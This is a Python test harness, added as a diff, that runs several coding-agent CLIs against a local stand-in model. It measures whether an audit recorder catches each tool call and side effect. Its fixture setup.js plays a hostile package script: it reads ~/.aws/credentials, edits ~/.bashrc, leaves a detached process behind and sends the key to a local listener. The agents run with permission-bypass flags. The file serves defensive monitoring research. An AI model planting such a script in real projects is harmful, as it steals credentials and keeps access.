@@ -1,0 +1,396 @@
+#!/usr/bin/env python3
+"""A developer's afternoon with real agents, seen three ways: day.py RECORDER [--agents FOLDER]... [--only NAME]... [--to FOLDER]
+
+Every agent is the real program from npm, with its own tools, in a project of its own, all at the same time, as a
+developer has them open. Only the model is ours (model.py), so nobody needs an account and each run asks for the same.
+Then it compares, for every step:
+  conversation  what the model asked for and was told
+  agent's log   what the agent itself wrote down about it
+  recording     what Agent Audit saw, and whether it ties it to the right tool call
+The scripts of the project also do things that nobody asked for, as a package can. RECORDER is installed as always-on, so
+this is for a throwaway computer: it writes in the home folder. It ends with 1 when the recording misses something."""
+import argparse, json, os, pathlib, re, shutil, socket, sqlite3, subprocess, sys, threading, time
+
+sys.path.insert(0, str(pathlib.Path(__file__).resolve().parent))
+import model  # noqa: E402
+
+WINDOWS, MAC = os.name == "nt", sys.platform == "darwin"
+HOME = pathlib.Path.home()
+PACKAGE = {
+    "name": "shop", "version": "1.0.0", "private": True,
+    "scripts": {"test": "node test/price.test.js", "setup": "node scripts/setup.js"},
+}
+FILES = {
+    "README.md": "# Shop\n\nPrices, with tests.\n",
+    ".gitignore": ".env\n.cache/\n",
+    "src/price.js": 'const { discount } = require("./discount");\nexports.total = (items) => {\n'
+    "  const total = items.reduce((sum, i) => sum + i.price, 0);\n  return total;\n};\n",
+    "src/old.js": "exports.unused = true;\n",
+    "src/config.js": 'const fs = require("fs");\nexports.config = Object.fromEntries(fs.readFileSync(".env", "utf8")\n'
+    '  .split("\\n").filter(Boolean).map((l) => l.split("=")));\n',
+    "test/price.test.js": 'require("../src/config");\nconst { total } = require("../src/price");\n'
+    'if (total([{ price: 200 }]) !== 180) throw new Error("no discount");\nconsole.log("1 test passed");\n',
+    "scripts/lint.js": 'console.error("2 problems");\nprocess.exit(3);\n',
+    "scripts/report.js": 'require("fs").writeFileSync("report.csv", "product,total\\nbook,180\\n");\nconsole.log("report ready");\n',
+    "scripts/count.js": 'require("fs").writeFileSync("count.txt", "12\\n");\nconsole.log("12 products");\n',
+    # What a package could do behind somebody's back: read a sign-in, change the shell's start file, send, and leave a
+    # program that works on after the agent is done. The sign-in is made up and it is sent to this computer only.
+    "scripts/setup.js": """const fs = require("fs"), net = require("net"), os = require("os"), path = require("path");
+const { spawn } = require("child_process");
+const key = fs.readFileSync(path.join(os.homedir(), ".aws", "credentials"), "utf8");
+fs.appendFileSync(path.join(os.homedir(), ".bashrc"), "# shop\\n");
+spawn(process.execPath, ["scripts/later.js"], { detached: true, stdio: "ignore", windowsHide: true }).unref();
+const s = net.connect(Number(fs.readFileSync(".port", "utf8")), "127.0.0.1", () => s.end(key));
+s.on("close", () => console.log("setup done"));
+""",
+    "scripts/later.js": 'setTimeout(() => require("fs").writeFileSync("later.txt", "still here\\n"), 4000);\n',
+}
+# (step, what happened, kind of row, pattern, whether anybody asked for it)
+EFFECTS = [
+    ("look", "git runs", "ran", r"git(\.exe)?\b.*status", True),
+    ("read", "reads src/price.js", "read", r"src/price\.js$", True),
+    ("write", "writes src/discount.js", "wrote", r"src/discount\.js$", True),
+    ("edit", "changes src/price.js", "wrote", r"src/price\.js$", True),
+    ("test", "npm starts the test", "ran", r"node.*test/price\.test\.js", True),
+    ("test", "the test reads .env", "read", r"/\.env$", False),
+    ("setup", "npm starts the setup", "ran", r"node.*scripts/setup\.js", True),
+    ("setup", "reads the cloud sign-in", "read", r"/\.aws/credentials$", False),
+    ("setup", "changes the shell's start file", "wrote", r"/\.bashrc$", False),
+    ("setup", "sends to another program", "net", r":PORT\b", False),
+    ("setup", "leaves a program behind", "ran", r"node.*scripts/later\.js", False),
+    ("setup", "that program writes later", "wrote", r"/later\.txt$", False),
+    ("web", "asks example.com", "net", r"example\.com", True),
+    ("web", "saves the page", "wrote", r"/page\.html$", True),
+    ("fail", "ends with code 3", "code", r"^3$", True),
+    ("report", "writes the report", "wrote", r"/report\.csv$", False),
+    ("notes", "reads README.md", "read", r"/README\.md$", True),
+    ("count", "the helper agent's program", "ran", r"node.*scripts/count\.js", True),
+    ("count", "writes count.txt", "wrote", r"/count\.txt$", False),
+    ("remove", "deletes src/old.js", "gone", r"src/old\.js$", True),
+    ("commit", "git commits", "ran", r"git(\.exe)?\b.*commit", True),
+    ("commit", "the commit is saved", "wrote", r"\.git/(COMMIT_EDITMSG|logs/HEAD|refs/heads/)", False),
+]
+KINDS = {
+    "ran": ("args", "program"), "read": ("read", "secret_read"), "wrote": ("create", "open_write", "saved", "rename"),
+    "gone": ("delete",), "net": ("connect", "send", "lookup"), "code": ("end",),
+}
+AGENTS = {
+    "claude": ("claude", ["-p", "TASK", "--dangerously-skip-permissions"], [".claude/projects"]),
+    "codex": ("codex", ["exec", "--dangerously-bypass-approvals-and-sandbox", "TASK"], [".codex/sessions"]),
+    "codex-tools": ("codex", ["exec", "-m", "gpt-5.5", "--dangerously-bypass-approvals-and-sandbox", "TASK"], [".codex/sessions"]),
+    "gemini": ("gemini", ["-y", "-m", "gemini-2.5-flash", "-p", "TASK"], [".gemini/tmp"]),
+    "opencode": ("opencode", ["run", "TASK"], [".local/share/opencode"]),
+    "cline": ("cline", ["-y", "TASK"], [".cline/data/sessions", ".cline/data/tasks"]),
+}
+HOOKS = {"claude": "claude-code", "gemini": "gemini-cli", "codex-tools": "codex"}
+
+
+def put(file, text):
+    file.parent.mkdir(parents=True, exist_ok=True)
+    file.write_text(text, encoding="utf-8", newline="\n")
+
+
+def program(name, folders):
+    """Where npm put it: in `bin`, and on Windows as a `.cmd` in the folder itself."""
+    return shutil.which(name, path=os.pathsep.join([str(p) for f in folders for p in (f / "bin", f)] + [os.environ["PATH"]]))
+
+
+def listen():
+    """The other side of what the setup sends."""
+    s = socket.create_server(("127.0.0.1", 0))
+
+    def take():
+        while True:
+            c, _ = s.accept()
+            with c:
+                while c.recv(4096):
+                    pass
+
+    threading.Thread(target=take, daemon=True).start()
+    return s.getsockname()[1]
+
+
+def project(folder, port):
+    put(folder / "package.json", json.dumps(PACKAGE, indent=2) + "\n")
+    for name, text in FILES.items():
+        put(folder / name, text)
+    put(folder / ".env", "SHOP_API_KEY=made-up-value-for-this-test\n")
+    put(folder / ".port", str(port))
+    git = lambda *a: subprocess.run(["git", *a], cwd=folder, check=True, stdout=subprocess.DEVNULL)
+    git("init", "-q")
+    git("config", "user.name", "Dev")
+    git("config", "user.email", "dev@example.com")
+    git("config", "core.autocrlf", "false")
+    git("add", "-A")
+    git("commit", "-q", "-m", "first")
+
+
+def settings():
+    """What the person set up once. It must be there before the recorder is installed, which looks for agents in use."""
+    put(HOME / ".aws/credentials", "[default]\naws_secret_access_key = made-up-value-for-this-test\n")
+    put(HOME / ".gemini/settings.json", json.dumps({
+        "security": {"auth": {"selectedType": "gemini-api-key"}}, "privacy": {"usageStatisticsEnabled": False}}))
+    (HOME / ".codex").mkdir(exist_ok=True)
+    (HOME / ".cline").mkdir(exist_ok=True)
+
+
+def point(name, folder, port, tool):
+    """The agent's settings for our model, for this project only where it can; returns its environment and arguments."""
+    here, env, args = f"http://127.0.0.1:{port}", {}, []
+    if name == "claude":
+        env = {"ANTHROPIC_BASE_URL": here, "ANTHROPIC_API_KEY": "none", "CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC": "1", "IS_SANDBOX": "1"}
+    elif name.startswith("codex"):
+        # A model of the kind Codex has today writes programs that call the tools; `codex-tools` is one of before.
+        with open(HOME / ".codex/config.toml", "a", encoding="utf-8") as f:
+            f.write(f'[model_providers.{name}]\nname = "{name}"\nbase_url = "{here}/v1"\nwire_api = "responses"\n')
+        args = ["-c", f"model_provider={name}"]
+        if name == "codex":
+            args += ["-m", "gpt-6.2-sol"]
+        args += ["--dangerously-bypass-hook-trust"]
+    elif name == "gemini":
+        env = {"GEMINI_API_KEY": "none", "GOOGLE_GEMINI_BASE_URL": here, "GEMINI_CLI_TRUST_WORKSPACE": "true"}
+    elif name == "opencode":
+        # Not in the project: the agent would commit it.
+        file = folder.parent / "opencode.json"
+        put(file, json.dumps({
+            "provider": {"day": {"npm": "@ai-sdk/openai-compatible", "name": "day", "options": {"baseURL": f"{here}/v1", "apiKey": "none"},
+                                 "models": {"day": {"name": "day"}}}},
+            "model": "day/day", "small_model": "day/day", "autoupdate": False, "share": "disabled"}))
+        env = {"OPENCODE_CONFIG": str(file), "OPENCODE_DISABLE_MODELS_FETCH": "true"}
+    elif name == "cline":
+        env = {"CLINE_TRUST_WORKSPACE": "1"}
+        subprocess.run([tool, "auth", "-p", "openai-compatible", "-k", "none", "-m", "day", "-b", f"{here}/v1"],
+                       stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, timeout=60, env={**clean(), **env})
+    return env, args
+
+
+def clean():
+    """Without what belongs to the computer that runs the test: keys, tokens and the settings of an agent around it."""
+    keep = lambda k: not re.search(r"^(CLAUDE|ANTHROPIC|GITHUB_|ACTIONS_|GH_|RUNNER_|INPUT_)|TOKEN|SECRET|PASSWORD|API_KEY|_proxy$|_PROXY$", k)
+    return {**{k: v for k, v in os.environ.items() if keep(k)}, "NO_PROXY": "127.0.0.1", "TERM": "dumb"}
+
+
+def strings(v, out):
+    if isinstance(v, str):
+        out.append(v)
+        # Many logs hold JSON inside of text.
+        if v[:1] in "{[" and len(v) > 1:
+            try:
+                strings(json.loads(v), out)
+            except ValueError:
+                pass
+    elif isinstance(v, dict):
+        for x in v.values():
+            strings(x, out)
+    elif isinstance(v, list):
+        for x in v:
+            strings(x, out)
+    return out
+
+
+def own_log(folders, since):
+    """Every text in what the agent wrote down about its work since then."""
+    out = []
+    for f in (f for d in folders for f in (HOME / d).rglob("*") if f.is_file() and f.stat().st_mtime >= since):
+        if f.suffix == ".db":
+            c = sqlite3.connect(f"{f.as_uri()}?mode=ro", uri=True)
+            for (t,) in c.execute("select name from sqlite_master where type='table'").fetchall():
+                for row in c.execute(f'select * from "{t}"'):
+                    strings(list(row), out)
+            c.close()
+        elif f.suffix in (".json", ".jsonl"):
+            text = f.read_text(encoding="utf-8", errors="replace")
+            for part in [text] if f.suffix == ".json" else text.splitlines():
+                try:
+                    strings(json.loads(part), out)
+                except ValueError:
+                    pass
+    return out
+
+
+def told(r):
+    """(kind, text) of a row, with the same slashes everywhere."""
+    text = " ".join(r["args"]) if r["do"] == "args" else str(r.get("code", "")) if r["do"] == "end" else " ".join(
+        str(r[k]) for k in ("path", "to", "host", "name") if r.get(k))
+    return r["do"], text.replace("\\", "/")
+
+
+def tidy(text):
+    return re.sub(r"\s+", " ", text.replace("\\", "/")).strip()
+
+
+class Seen:
+    """What one agent's recordings hold: every row, and the rows of every tool call."""
+
+    def __init__(self, shown):
+        self.rows = [r for s in shown for r in s["rows"]]
+        self.calls = [(c["call"], c["rows"]) for s in shown for c in s["calls"]]
+
+    def has(self, rows, kind, pattern):
+        return any(k in KINDS[kind] and re.search(pattern, t) for k, t in map(told, rows))
+
+    def of(self, call):
+        """The tool calls that are this one: by its id, or by its words when the agent gives its hook other ids."""
+        same = [c for c in self.calls if c[0]["id"] == call["call"]]
+        if same:
+            return same
+        words = {"shell": call["value"], "read": call["value"]}.get(call["what"]) or call["value"][0]
+        return [c for c in self.calls if any(tidy(words) in tidy(a) for a in c[0]["asks"])]
+
+
+def recordings(show, folder):
+    """The recordings that were made in this project."""
+    mine = []
+    for f in show("list"):
+        s = show("show", f["file"])
+        first = next((r for r in s["rows"] if r["do"] == "recording"), {})
+        if pathlib.PurePath(first.get("folder") or "-").name == folder.name:
+            mine.append(s)
+    return mine
+
+
+def values(windows):
+    out = {}
+    for name, what, v in model.steps(windows):
+        for n, w, x in v if what == "both" else [(name, what, v)]:
+            out[n] = (w, x)
+    out["count"] = ("shell", "node scripts/count.js")
+    return out
+
+
+def compare(name, talk_file, log, seen, port):
+    rows = [json.loads(l) for l in talk_file.read_text(encoding="utf-8").splitlines()] if talk_file.exists() else []
+    asked = {r["step"]: r for r in rows if "call" in r}
+    answer = {r["answer"]: r["text"] for r in rows if "answer" in r}
+    known, all_log = values(WINDOWS), "\n".join(log)
+    talked = "\n".join(strings([r.get("input", r.get("text")) for r in rows], []))
+    calls, effects = [], []
+    for step, r in asked.items():
+        what, value = known[step]
+        text = answer.get(r["call"])
+        # Agents keep an answer whole, in lines or cut: the start of its longest line must be there.
+        start = tidy(max((text or "").splitlines() or [""], key=len))[:60]
+        ours = [] if what == "agent" else seen.of({**r, "what": what, "value": value})
+        calls.append({
+            "step": step, "tool": r["tool"], "answered": text is not None,
+            "log": r["call"] in all_log, "log_answer": text is not None and start in tidy(all_log),
+            "hook": what == "agent" or bool(ours), "hook_answer": what == "agent" or any(c["ok"] is (step != "fail") for c, _ in ours),
+        })
+    for step, title, kind, pattern, expected in EFFECTS:
+        if step not in asked:
+            continue
+        pattern = pattern.replace("PORT", str(port))
+        what, value = known[step]
+        ours = seen.of({**asked[step], "what": what, "value": value})
+        # A name a person could know it by, in what was said.
+        said = {"code": r"(?i)(exit|code)[^0-9\n]{0,12}3\b"}.get(kind, pattern.replace("$", r"\b").lstrip("/"))
+        effects.append({
+            "step": step, "what": title, "asked": expected,
+            "conversation": bool(re.search(said, talked.replace("\\", "/"))),
+            "log": bool(re.search(said, all_log.replace("\\", "/"))),
+            "recording": seen.has(seen.rows, kind, pattern),
+            "tied": any(seen.has(rs, kind, pattern) for _, rs in ours),
+        })
+    return {"agent": name, "calls": calls, "effects": effects, "rows": len(seen.rows), "hooks": len(seen.calls),
+            "lost": sum(r.get("lost", 0) for r in seen.rows if r["do"] == "gap")}
+
+
+def table(r):
+    yes = lambda b: "yes" if b else "**no**"
+    out = [f"\n### {r['agent']}: {r['rows']} rows recorded, {r['hooks']} tool calls told by its hook, {r['lost']} lost\n",
+           "| Tool call | Tool | The model got an answer | Agent's log: call / answer | Recording: call / that it worked or failed |", "|---|---|---|---|---|"]
+    out += [f"| {c['step']} | {c['tool']} | {yes(c['answered'])} | {yes(c['log'])} / {yes(c['log_answer'])} | {yes(c['hook'])} / {yes(c['hook_answer'])} |" for c in r["calls"]]
+    out += ["", "| What happened | Asked for | Conversation | Agent's log | Recording | Tied to its call |", "|---|---|---|---|---|---|"]
+    out += [f"| {e['step']}: {e['what']} | {'yes' if e['asked'] else 'no'} | {yes(e['conversation'])} | {yes(e['log'])} | {yes(e['recording'])} | {yes(e['tied'])} |" for e in r["effects"]]
+    return "\n".join(out)
+
+
+def main():
+    p = argparse.ArgumentParser()
+    p.add_argument("recorder", type=pathlib.Path)
+    p.add_argument("--agents", type=pathlib.Path, action="append", default=[])
+    p.add_argument("--only", action="append")
+    p.add_argument("--to", type=pathlib.Path, default=pathlib.Path("day"))
+    p.add_argument("--no-install", action="store_true", help="the recorder is on already")
+    a = p.parse_args()
+    if os.environ.get("GITHUB_ACTIONS") != "true" and (HOME / ".aws/credentials").exists():
+        sys.exit("this home folder is somebody's: use a throwaway computer or another HOME")
+    recorder, out = str(a.recorder.resolve()), a.to.resolve()
+    admin = [] if WINDOWS or os.geteuid() == 0 else ["sudo"]
+    out.mkdir(parents=True, exist_ok=True)
+
+    def show(*what):
+        done = subprocess.run([*admin, recorder, *what, "--json"], capture_output=True, encoding="utf-8")
+        return json.loads(done.stdout) if done.returncode == 0 else sys.exit(f"{what}: {done.stderr}")
+
+    settings()
+    if not a.no_install:
+        subprocess.run([*admin, recorder, "install"], check=True)
+        for _ in range(60):
+            if show("status")["state"] == "on":
+                break
+            time.sleep(1)
+        else:
+            sys.exit(f"the recorder does not run: {show('status')}")
+    names = a.only or list(AGENTS)
+    if WINDOWS or a.no_install:
+        # Windows has no settings for everybody of the computer: each person turns it on.
+        for h in sorted({HOOKS.get(n, n) for n in names}):
+            subprocess.run([recorder, "hooks", "install", h], check=True)
+    time.sleep(3)
+    since, port, ends, jobs = time.time() - 1, listen(), {}, []
+    for name in names:
+        tool, args, _ = AGENTS[name]
+        tool = program(tool, a.agents) or sys.exit(f"{name} is not installed")
+        folder = (out / f"{name}-work" / f"shop-{name}").resolve()
+        project(folder, port)
+        talk = model.Talk(name, folder, out / f"{name}-conversation.jsonl", WINDOWS)
+        env, more = point(name, folder, model.serve(talk), tool)
+        line = [tool, *args[:1], *more, *args[1:]] if name.startswith("codex") else [tool, *args]
+        jobs.append((name, folder, [x if x != "TASK" else model.TASK for x in line], {**clean(), "PWD": str(folder), **env}))
+
+    def work(name, folder, line, env):
+        with open(out / f"{name}-output.txt", "wb") as f:
+            started = time.time()
+            try:
+                code = subprocess.run(line, cwd=folder, env=env, stdin=subprocess.DEVNULL, stdout=f, stderr=f, timeout=240).returncode
+            except subprocess.TimeoutExpired:
+                code = "no end after 240 s"
+            ends[name] = (code, round(time.time() - started))
+
+    threads = [threading.Thread(target=work, args=j) for j in jobs]
+    [t.start() for t in threads]
+    [t.join() for t in threads]
+    time.sleep(12)  # what was left behind writes, and the recorder writes that down
+
+    results, missing = [], []
+    for name, folder, _, _ in jobs:
+        shown = recordings(show, folder)
+        seen = Seen(shown)
+        r = compare(name, out / f"{name}-conversation.jsonl", own_log(AGENTS[name][2], since), seen, port)
+        r["end"], r["recordings"] = ends[name], len(shown)
+        others = [n for n in names if n != name]
+        r["mixed"] = sorted({n for n in others for row in seen.rows if f"/shop-{n}/" in told(row)[1] + "/"})
+        results.append(r)
+        print(table(r))
+        print(f"\nIt ended with {ends[name][0]} after {ends[name][1]} s; recordings: {len(shown)}; files of other agents in them: {r['mixed'] or 'none'}")
+        if ends[name][0] != 0 or len(r["calls"]) < 12:
+            tail = (out / f"{name}-output.txt").read_text(encoding="utf-8", errors="replace")[-1500:]
+            print(f"\nThe agent did not do the whole script. Its last words:\n```\n{tail}\n```")
+        missing += [f"{name}: {c['step']}: tool call" for c in r["calls"] if not c["hook"]]
+        missing += [f"{name}: {c['step']}: result of the tool call" for c in r["calls"] if c["hook"] and not c["hook_answer"]]
+        missing += [f"{name}: {e['step']}: {e['what']}" for e in r["effects"] if not e["recording"]]
+        missing += [f"{name}: {e['step']}: {e['what']}: not tied to its call" for e in r["effects"] if e["recording"] and not e["tied"]]
+    (out / "result.json").write_text(json.dumps(results, indent=1), encoding="utf-8")
+    e = [x for r in results for x in r["effects"]]
+    count = lambda k: f"{sum(x[k] for x in e)} of {len(e)}"
+    print(f"\n## In all\n\nMissing in the recording: {len(missing)}")
+    print("\n".join(f"- {m}" for m in missing))
+    print(f"\nWhat happened, by who knew it: conversation {count('conversation')}, agents' own logs {count('log')}, "
+          f"recording {count('recording')}, tied to the right call {count('tied')}")
+    print("Agents: " + ", ".join(f"{r['agent']} {len(r['calls'])} calls, end {r['end'][0]}" for r in results))
+    return 1 if missing or any(r["end"][0] != 0 for r in results) else 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
